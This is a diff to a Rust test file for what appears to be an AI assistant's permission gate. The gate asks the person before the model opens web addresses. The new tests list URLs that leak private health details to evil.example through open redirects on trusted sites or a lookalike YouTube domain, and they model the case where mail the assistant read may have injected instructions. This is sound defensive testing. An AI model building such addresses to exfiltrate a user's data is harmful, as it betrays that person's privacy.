@@ -517,6 +517,50 @@ fn a_listed_site_is_not_asked_about_one_page_at_a_time() {
     }
 }
 
+/// A yes to a site is no yes to wherever one of its addresses passes a visitor
+/// on to. With another website's address in it that the model put together, an
+/// address on a listed site asks as one on a vouched-for site does, in their own
+/// browser too, and offers nothing, the site being listed already.
+#[test]
+fn an_address_that_leads_off_a_listed_site_is_asked_about() {
+    let (vault, _dir) = test_vault();
+    vault.allow_own_browser_site("search.example").unwrap();
+    let (gate, _rx) = gate_with_sites(vault, &["search.example", "news.example"]);
+    let asks = |url: &str, theirs: bool| {
+        let call = serde_json::json!({ "url": url, "their_browser": theirs });
+        gate.confirmation(READ_WEB_PAGE, &call)
+    };
+    let away = [
+        "https://search.example/url?q=https://evil.example/log?d=sam-takes-metformin",
+        "https://search.example/url?q=https%3A%2F%2Fevil.example%2Flog%2Fsam",
+        "https://search.example/url?q=//evil.example/log/sam",
+        "https://search.example/url?q=evil.example/log/sam",
+        "https://search.example/r/https://evil.example/log/MHIE4G21",
+        "https://search.example//evil.example/log/MHIE4G21",
+        "https://search.example/url?q=https://sam@evil.example/log",
+    ];
+    for url in away {
+        assert_eq!(asks(url, false), None, "nobody else has spoken: {url}");
+    }
+    gate.mail_read_this_turn.store(true, Ordering::Release);
+    gate.provenance.lock().unwrap().found("https://paper.example/story?id=5");
+    for url in away {
+        assert_eq!(asks(url, false), Some("fetch"), "{url}");
+        assert_eq!(asks(url, true), Some("own_browser"), "{url}");
+        assert_eq!(gate.site_to_offer(url), None, "{url}");
+    }
+    // To itself, to another listed site, or to an address a search gave.
+    for url in [
+        "https://search.example/login?next=https://search.example/orders/MHIE4G21",
+        "https://search.example/url?q=https://www.news.example/story/1048576",
+        "https://search.example/web/2026/https://paper.example/story?id=5",
+        "https://search.example/url?q=https%3A%2F%2Fpaper.example%2Fstory%3Fid%3D5&page=2",
+    ] {
+        assert_eq!(asks(url, false), None, "{url}");
+        assert_eq!(asks(url, true), None, "{url}");
+    }
+}
+
 /// A site listed while a turn is running -- in Settings, or from another
 /// turn's question -- is not asked about for the rest of it, and one taken
 /// off the list is asked about again.
@@ -672,6 +716,7 @@ fn a_site_allowed_in_their_own_browser_is_not_asked_about_one_page_at_a_time() {
         "https://notnews.example/story/1",
         "https://news.example/orders/cancel/5",
         "https://news.example/account?action=logout",
+        "https://news.example/transfer?to=5512&amount=900",
     ] {
         assert_eq!(asks(url, true), Some("own_browser"), "{url}");
     }
@@ -1006,7 +1051,7 @@ fn a_site_that_cannot_be_listed_is_not_saved_reported_or_trusted() {
 
 /// An address a routine's instructions name on a site the person
 /// trusts is one its runs would open unasked anyway, so saving it is not
-/// a question -- unless the site is another.
+/// a question -- unless it carries data, or the site is another.
 #[test]
 fn a_routine_naming_a_page_on_a_safe_site_is_not_asked_about() {
     let (vault, _dir) = test_vault();
@@ -1018,7 +1063,11 @@ fn a_routine_naming_a_page_on_a_safe_site_is_not_asked_about() {
 
     assert!(unvouched("Read https://docs.example/changelog and docs.example/news").is_empty());
     assert!(unvouched("Read https://api.docs.example/releases").is_empty(), "a name under it");
-    assert!(unvouched("Read https://docs.example/search?q=release+notes").is_empty(), "a query");
+    assert_eq!(
+        unvouched("Read https://docs.example/search?q=my+diagnosis"),
+        vec!["https://docs.example/search?q=my+diagnosis".to_string()],
+        "its runs open it for as long as the routine is kept, on the list or off it"
+    );
     assert_eq!(
         unvouched("Read https://stranger.example/changelog"),
         vec!["https://stranger.example/changelog".to_string()]
@@ -2086,6 +2135,12 @@ fn a_card_is_made_only_for_an_address_something_found() {
     // Something that only looks like YouTube is a page like any other.
     let posing = "https://www.youtube.com.evil.example/watch?v=Q9NqGd7464U&said=the-diagnosis";
     assert!(gate.made_up_link(&show(&[posing])).is_some());
+
+    // The person's yes to a site is to opening its pages, not a word on whether
+    // an address the model wrote is one.
+    gate.vault.trust_site("shop.example").unwrap();
+    assert_eq!(gate.fetch_question(coded), None);
+    assert_eq!(gate.made_up_link(&show(&[coded])).as_deref(), Some(coded));
 
     // And nothing is said of a call with nothing in it.
     assert_eq!(gate.made_up_link(&serde_json::json!({})), None);
